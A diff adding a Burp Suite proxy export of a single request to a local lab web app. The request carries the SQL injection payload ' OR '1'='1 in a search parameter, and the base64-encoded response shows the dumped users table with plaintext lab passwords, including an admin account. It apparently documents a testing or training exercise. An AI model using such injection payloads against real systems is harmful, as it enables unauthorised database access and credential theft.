@@ -1,0 +1,42 @@
+<?xml version="1.0"?>
+<!DOCTYPE items [
+<!ELEMENT items (item*)>
+<!ATTLIST items burpVersion CDATA "">
+<!ATTLIST items exportTime CDATA "">
+<!ELEMENT item (time, url, host, port, protocol, method, path, extension, request, status, responselength, mimetype, response, comment)>
+<!ELEMENT time (#PCDATA)>
+<!ELEMENT url (#PCDATA)>
+<!ELEMENT host (#PCDATA)>
+<!ATTLIST host ip CDATA "">
+<!ELEMENT port (#PCDATA)>
+<!ELEMENT protocol (#PCDATA)>
+<!ELEMENT method (#PCDATA)>
+<!ELEMENT path (#PCDATA)>
+<!ELEMENT extension (#PCDATA)>
+<!ELEMENT request (#PCDATA)>
+<!ATTLIST request base64 (true|false) "false">
+<!ELEMENT status (#PCDATA)>
+<!ELEMENT responselength (#PCDATA)>
+<!ELEMENT mimetype (#PCDATA)>
+<!ELEMENT response (#PCDATA)>
+<!ATTLIST response base64 (true|false) "false">
+<!ELEMENT comment (#PCDATA)>
+]>
+<items burpVersion="2026.12.4" exportTime="Wed Dec 30 09:27:44 EST 2026">
+  <item>
+    <time>Wed Dec 30 09:26:59 EST 2026</time>
+    <url><![CDATA[http://127.0.0.1:5000/search?q=%27%20OR%20%271%27=%271]]></url>
+    <host ip="127.0.0.1">127.0.0.1</host>
+    <port>5000</port>
+    <protocol>http</protocol>
+    <method><![CDATA[GET]]></method>
+    <path><![CDATA[/search?q=%27%20OR%20%271%27=%271]]></path>
+    <extension>null</extension>
+    <request base64="true"><![CDATA[R0VUIC9zZWFyY2g/cT0lMjclMjBPUiUyMCUyNzElMjc9JTI3MSBIVFRQLzEuMQ0KSG9zdDogMTI3LjAuMC4xOjUwMDANCnNlYy1jaC11YTogIkNocm9taXVtIjt2PSIxNTkiLCAiTm90L0EpQnJhbmQiO3Y9IjgiDQpzZWMtY2gtdWEtbW9iaWxlOiA/MA0Kc2VjLWNoLXVhLXBsYXRmb3JtOiAiTGludXgiDQpVcGdyYWRlLUluc2VjdXJlLVJlcXVlc3RzOiAxDQpVc2VyLUFnZW50OiBNb3ppbGxhLzUuMCAoWDExOyBMaW51eCB4ODZfNjQpIEFwcGxlV2ViS2l0LzUzNy4zNiAoS0hUTUwsIGxpa2UgR2Vja28pIENocm9tZS8xNTkuMC4wLjAgU2FmYXJpLzUzNy4zNg0KQWNjZXB0OiB0ZXh0L2h0bWwsYXBwbGljYXRpb24veGh0bWwreG1sLGFwcGxpY2F0aW9uL3htbDtxPTAuOSxpbWFnZS9qeGwsaW1hZ2UvYXZpZixpbWFnZS93ZWJwLGltYWdlL2FwbmcsKi8qO3E9MC44LGFwcGxpY2F0aW9uL3NpZ25lZC1leGNoYW5nZTt2PWIzO3E9MC43DQpTZWMtRmV0Y2gtU2l0ZTogbm9uZQ0KU2VjLUZldGNoLU1vZGU6IG5hdmlnYXRlDQpTZWMtRmV0Y2gtVXNlcjogPzENClNlYy1GZXRjaC1EZXN0OiBkb2N1bWVudA0KQWNjZXB0LUVuY29kaW5nOiBnemlwLCBkZWZsYXRlLCBicg0KQWNjZXB0LUxhbmd1YWdlOiBlbi1VUyxlbjtxPTAuOQ0KQ29ubmVjdGlvbjoga2VlcC1hbGl2ZQ0KDQo=]]></request>
+    <status>200</status>
+    <responselength>304</responselength>
+    <mimetype>script</mimetype>
+    <response base64="true"><![CDATA[SFRUUC8xLjEgMjAwIE9LDQpTZXJ2ZXI6IFdlcmt6ZXVnLzMuMS45IFB5dGhvbi8zLjExLjE4DQpEYXRlOiBXZWQsIDMwIERlYyAyMDI2IDE0OjI3OjAwIEdNVA0KQ29udGVudC1UeXBlOiB0ZXh0L2h0bWw7IGNoYXJzZXQ9dXRmLTgNCkNvbnRlbnQtTGVuZ3RoOiAxMjkNCkNvbm5lY3Rpb246IGNsb3NlDQoNClsoMSwgJiMzOTtzYW0mIzM5OywgJiMzOTtzYW1AbGFiLmxvY2FsJiMzOTssICYjMzk7c2FtMTIzJiMzOTspLCAoMiwgJiMzOTthZG1pbiYjMzk7LCAmIzM5O2FkbWluQGxhYi5sb2NhbCYjMzk7LCAmIzM5O2FkbWluJiMzOTspXQ==]]></response>
+    <comment></comment>
+  </item>
+</items>
